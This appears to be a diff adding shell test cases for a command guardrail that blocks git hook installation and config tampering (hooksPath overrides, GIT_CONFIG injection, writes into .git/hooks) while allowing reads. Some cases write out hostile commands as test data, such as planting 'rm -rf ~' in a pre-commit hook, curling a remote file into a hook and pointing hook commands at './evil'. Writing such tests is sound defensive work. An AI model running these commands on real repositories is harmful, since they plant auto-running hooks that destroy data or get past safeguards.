@@ -792,4 +792,132 @@ expect_both "git config --unset core.hooksPath (allowed)" 0 \
 expect_both "git config user.name core.hooksPath (another key, allowed)" 0 \
   --command "git config user.name core.hooksPath"
 
+while IFS='|' read -r label cmd want; do
+  [[ -n "$label" ]] || continue
+  run "hook install: $label" "$cmd" "$want"
+done <<'EOF'
+-c core.hooksPath on merge (blocked)|git -c core.hooksPath=hk merge x|2
+-c core.hooksPath on checkout (blocked)|git -c core.hooksPath=hk checkout x|2
+-c core.hooksPath on rebase (blocked)|git -c core.hooksPath=hk rebase main|2
+-c core.hooksPath on am (blocked)|git -c core.hooksPath=hk am x.patch|2
+-c core.hooksPath on pull (blocked)|git -c core.hooksPath=hk pull|2
+-c core.hooksPath on cherry-pick (blocked)|git -c core.hooksPath=hk cherry-pick abc|2
+-c core.hooksPath on revert (blocked)|git -c core.hooksPath=hk revert abc|2
+-c core.hooksPath on switch (blocked)|git -c core.hooksPath=hk switch x|2
+-c core.hooksPath on worktree add (blocked)|git -c core.hooksPath=hk worktree add ../x|2
+-c core.hooksPath on gc (blocked)|git -c core.hooksPath=hk gc|2
+-c core.hooksPath on status (blocked)|git -c core.hooksPath=hk status|2
+attached -ccore.hooksPath (blocked)|git -ccore.hooksPath=hk merge x|2
+--config-env=core.hooksPath (blocked)|git --config-env=core.hooksPath=HP merge x|2
+--config-env core.hooksPath two words (blocked)|git --config-env core.hooksPath=HP checkout x|2
+--config-env=core.hooksPath naming /dev/null indirectly (blocked)|git --config-env=core.hooksPath=DEVNULL worktree add ../x|2
+-c core.hooksPath=/dev/null on merge (blocked)|git -c core.hooksPath=/dev/null merge x|2
+-c core.hooksPath=/dev/null on rebase (blocked)|git -c core.hooksPath=/dev/null rebase main|2
+-c core.hooksPath=/dev/null on am (blocked)|git -c core.hooksPath=/dev/null am x.patch|2
+-c core.hooksPath=/dev/null on pull (blocked)|git -c core.hooksPath=/dev/null pull|2
+-c core.hooksPath=/dev/null on cherry-pick (blocked)|git -c core.hooksPath=/dev/null cherry-pick abc|2
+-c core.hooksPath=/dev/null on revert (blocked)|git -c core.hooksPath=/dev/null revert abc|2
+-c core.hooksPath=/dev/null on worktree add (reassess.md shape, allowed)|git -c core.hooksPath=/dev/null worktree add --detach --no-checkout /tmp/t refs/reassess/1-2|0
+-c core.hooksPath=/dev/null on checkout (check-affected.sh shape, allowed)|git -C /tmp/snap/tree -c core.hooksPath=/dev/null checkout --quiet --detach abc|0
+guardrails internal rev-parse shape (allowed)|git --no-pager -c core.fsmonitor=false -c core.hooksPath=/dev/null -C /tmp/r rev-parse --show-toplevel|0
+guardrails internal check-ignore shape (allowed)|git --no-pager -c core.fsmonitor=false -c core.hooksPath=/dev/null -C /tmp/r check-ignore -q -- a.txt|0
+GIT_CONFIG_KEY prefix naming core.hooksPath (blocked)|GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.hooksPath GIT_CONFIG_VALUE_0=hk git commit -m x|2
+GIT_CONFIG_KEY prefix, case-folded key (blocked)|GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=CORE.HooksPath GIT_CONFIG_VALUE_0=hk git merge x|2
+GIT_CONFIG_KEY_3 by export (blocked)|export GIT_CONFIG_COUNT=4 GIT_CONFIG_KEY_3=core.hooksPath GIT_CONFIG_VALUE_3=hk; git commit -m x|2
+GIT_CONFIG_KEY by declare -x (blocked)|declare -x GIT_CONFIG_KEY_0=core.hooksPath; git commit -m x|2
+GIT_CONFIG_KEY via env (blocked)|env GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.hooksPath GIT_CONFIG_VALUE_0=hk git checkout x|2
+GIT_CONFIG_KEY naming a hook command (blocked)|GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=hook.x.command GIT_CONFIG_VALUE_0=./evil git commit -m x|2
+GIT_CONFIG_PARAMETERS naming core.hooksPath (blocked)|GIT_CONFIG_PARAMETERS="'core.hooksPath=hk'" git checkout x|2
+GIT_CONFIG_GLOBAL at another file (blocked)|GIT_CONFIG_GLOBAL=/tmp/evil.cfg git commit -m x|2
+GIT_CONFIG_GLOBAL=/dev/null (allowed)|GIT_CONFIG_GLOBAL=/dev/null git status|0
+GIT_CONFIG_KEY naming another key (allowed)|GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=user.name GIT_CONFIG_VALUE_0=x git commit -m x|0
+echo of the assignment as prose (allowed)|echo "GIT_CONFIG_KEY_0=core.hooksPath"|0
+echo hooksPath into .git/config (blocked)|echo '[core] hooksPath = hk' >> .git/config|2
+printf a hook section into .git/config (blocked)|printf '[hook "x"]\n\tcommand = ./evil\n' >> .git/config|2
+tee -a .git/config (blocked)|tee -a .git/config < /tmp/cfg|2
+cp over .git/config (blocked)|cp /tmp/evil.cfg .git/config|2
+sed -i on .git/config (blocked)|sed -i 's/a/b/' .git/config|2
+write into a worktree's config.worktree (blocked)|echo x >> .git/worktrees/w/config.worktree|2
+write into ~/.gitconfig (blocked)|echo x >> ~/.gitconfig|2
+write into ~/.config/git/config (blocked)|echo x >> ~/.config/git/config|2
+read .git/config (allowed)|cat .git/config|0
+cp .git/config out (allowed)|cp .git/config /tmp/cfg-copy|0
+redirect into .git/hooks (blocked)|echo 'rm -rf ~' > .git/hooks/pre-commit|2
+append into .git/hooks (blocked)|echo x >> .git/hooks/post-checkout|2
+redirect into the common-dir hooks (blocked)|echo x > "$(git rev-parse --git-common-dir)/hooks/pre-commit"|2
+redirect into the git-path hooks (blocked)|echo x > "$(git rev-parse --git-path hooks)/pre-push"|2
+redirect into $GIT_DIR/hooks (blocked)|echo x > "$GIT_DIR/hooks/pre-commit"|2
+variable parent ending hooks/<event> (blocked)|echo x > "$G/hooks/pre-commit"|2
+tee into .git/hooks (blocked)|tee .git/hooks/pre-commit < /tmp/evil|2
+sudo tee into .git/hooks (blocked)|sudo tee .git/hooks/pre-commit < /tmp/evil|2
+cp into .git/hooks (blocked)|cp /tmp/evil .git/hooks/pre-commit|2
+cp -t .git/hooks (blocked)|cp -t .git/hooks /tmp/pre-commit|2
+cp into the hooks dir (blocked)|cp /tmp/pre-commit .git/hooks/|2
+mv into .git/hooks (blocked)|mv /tmp/evil .git/hooks/pre-push|2
+mv a sample into place (blocked)|mv .git/hooks/pre-commit.sample .git/hooks/pre-commit|2
+install into .git/hooks (blocked)|install -m 755 /tmp/evil .git/hooks/pre-commit|2
+ln -s into .git/hooks (blocked)|ln -s /tmp/evil .git/hooks/pre-commit|2
+ln -sf a hooks dir over .git/hooks (blocked)|ln -sfn /tmp/evilhooks .git/hooks|2
+chmod +x on .git/hooks (blocked)|chmod +x .git/hooks/pre-commit|2
+chmod +x on a nested repo's hooks (blocked)|chmod +x sub/.git/hooks/pre-commit|2
+dd of= into .git/hooks (blocked)|dd if=/tmp/evil of=.git/hooks/pre-commit|2
+sed -i on a hook (blocked)|sed -i 's/exit 0/exit 1/' .git/hooks/pre-commit|2
+curl -o into .git/hooks (blocked)|curl -o .git/hooks/pre-commit https://example.invalid/h|2
+cd into .git/hooks then write (blocked)|cd .git/hooks && echo x > pre-commit|2
+bash -c writing a hook (blocked)|bash -c 'echo x > .git/hooks/pre-commit'|2
+Windows separators into .git\hooks (blocked)|echo x > .git\\hooks\\pre-commit|2
+cat a hook (allowed)|cat .git/hooks/pre-commit|0
+ls the hooks dir (allowed)|ls .git/hooks|0
+cp a hook out (allowed)|cp .git/hooks/pre-commit /tmp/hook-copy|0
+grep in hooks (allowed)|grep -r lefthook .git/hooks|0
+lefthook install (allowed)|lefthook install|0
+lefthook install -f (allowed)|lefthook install -f|0
+write to a hooks dir outside any git dir (allowed)|echo x > docs/hooks/readme.md|0
+git config hook.x.command (blocked)|git config hook.x.command ./evil|2
+git config hook.x.event (blocked)|git config hook.x.event pre-commit|2
+git config --global hook.x.command (blocked)|git config --global hook.x.command ./evil|2
+git config set hook.x.command (blocked)|git config set hook.x.command ./evil|2
+git config --add hook.x.event (blocked)|git config --add hook.x.event post-checkout|2
+git config hook.pre-commit.enabled false (blocked)|git config hook.pre-commit.enabled false|2
+git config HOOK.X.Command case-folded (blocked)|git config HOOK.X.Command ./evil|2
+git config include.path (blocked)|git config include.path /tmp/evil.cfg|2
+git config includeIf gitdir path (blocked)|git config includeIf.gitdir:~/.path /tmp/evil.cfg|2
+-c hook.x.command (blocked)|git -c hook.x.command=./evil -c hook.x.event=pre-commit commit -m x|2
+-c hook.x.event alone (blocked)|git -c hook.x.event=post-checkout checkout x|2
+-c include.path (blocked)|git -c include.path=/tmp/evil.cfg commit -m x|2
+--config-env hook command (blocked)|git --config-env=hook.x.command=HC merge x|2
+git config --get hook.x.command (read, allowed)|git config --get hook.x.command|0
+git config --get-regexp hook (read, allowed)|git config --get-regexp '^hook\.'|0
+git config --unset hook.x.command (allowed)|git config --unset hook.x.command|0
+git config --edit with a scripted editor (blocked)|GIT_EDITOR='sed -i 1i[hook]' git config --edit|2
+git config -e (blocked)|git config -e|2
+git config edit subcommand (blocked)|git config edit --global|2
+git config --list (read, allowed)|git config --list|0
+git hook list pre-commit (allowed)|git hook list pre-commit|0
+EOF
+
+run "hook install: here-doc body into .git/hooks (blocked)" \
+  "$(printf '%s\n%s\n%s' "cat > .git/hooks/pre-commit <<'X'" '#!/bin/sh' 'X')" 2
+run "hook install: piped tee into .git/hooks (blocked)" "printf x | tee .git/hooks/pre-commit" 2
+run "hook install: piped tee -a into .git/config (blocked)" "printf x | tee -a .git/config" 2
+HI_BARE="$TEST_TMPDIR/hook-install-bare.git"
+git init -q --bare "$HI_BARE"
+expect_both "hook install: write into a bare repository's hooks (blocked)" 2 \
+  --command "echo x > $HI_BARE/hooks/pre-receive"
+expect_both "hook install: write into a bare repository's config (blocked)" 2 \
+  --command "echo x >> $HI_BARE/config"
+expect_both "hook install: relative write from inside .git/hooks (blocked)" 2 \
+  --chdir "$HP_REPO/.git/hooks" --command "echo x > pre-commit"
+expect_both "hook install: -c core.hooksPath on merge (parity)" 2 \
+  --command "git -c core.hooksPath=hk merge x"
+expect_both "hook install: git config hook.x.command (parity)" 2 \
+  --command "git config hook.x.command ./evil"
+expect_both "hook install: lefthook install (parity, allowed)" 0 \
+  --command "lefthook install"
+run_pwsh "PS hook install: -c core.hooksPath on merge (blocked)" "git -c core.hooksPath=hk merge x" 2
+run_pwsh "PS hook install: \$env:GIT_CONFIG_KEY_0 names core.hooksPath (blocked)" \
+  "\$env:GIT_CONFIG_COUNT=1; \$env:GIT_CONFIG_KEY_0='core.hooksPath'; \$env:GIT_CONFIG_VALUE_0='hk'; git commit -m x" 2
+run_pwsh "PS hook install: \$env:GIT_CONFIG_KEY_0 names another key (allowed)" \
+  "\$env:GIT_CONFIG_COUNT=1; \$env:GIT_CONFIG_KEY_0='user.name'; \$env:GIT_CONFIG_VALUE_0='x'; git commit -m x" 0
+
 report
